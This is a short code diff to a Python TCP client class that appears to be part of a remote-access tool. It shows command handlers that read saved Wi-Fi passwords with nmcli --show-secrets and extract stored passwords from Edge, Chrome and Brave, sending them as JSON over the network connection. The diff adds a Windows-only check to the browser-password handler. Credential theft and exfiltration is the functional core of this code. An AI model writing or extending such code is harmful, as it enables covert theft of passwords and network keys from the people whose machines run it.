@@ -144,16 +144,22 @@ class TCPClient(TCPParent):
                 response = f"nmcli --show-secrets connection show {ssid} | grep 802-11-wireless-security.psk:"
             self.execute_shell(response, True)
         elif response == "Browser-Password":
-            output = {}
-            password = BrowserPasswordExtractor()
+            if isWindows:
+                output = {}
+                password = BrowserPasswordExtractor()
 
-            output["Edge"] = password(*password.getLocalPath(("Microsoft", "Edge")))
-            output["Chrome"] = password(*password.getLocalPath(("Google", "Chrome")))
-            output["Brave"] = password(
-                *password.getLocalPath(("BraveSoftware", "Brave-Browser"))
-            )
+                output["Edge"] = password(*password.getLocalPath(("Microsoft", "Edge")))
+                output["Chrome"] = password(
+                    *password.getLocalPath(("Google", "Chrome"))
+                )
+                output["Brave"] = password(
+                    *password.getLocalPath(("BraveSoftware", "Brave-Browser"))
+                )
 
-            self.send(json.dumps(output))
+                self.send(json.dumps(output))
+            else:
+                output = {"message": "Supports only windows for now"}
+                self.send(json.dumps(output))
         return
 
     def execute_shell(self, command: str, send: bool = False) -> tuple[bytes, bytes]:
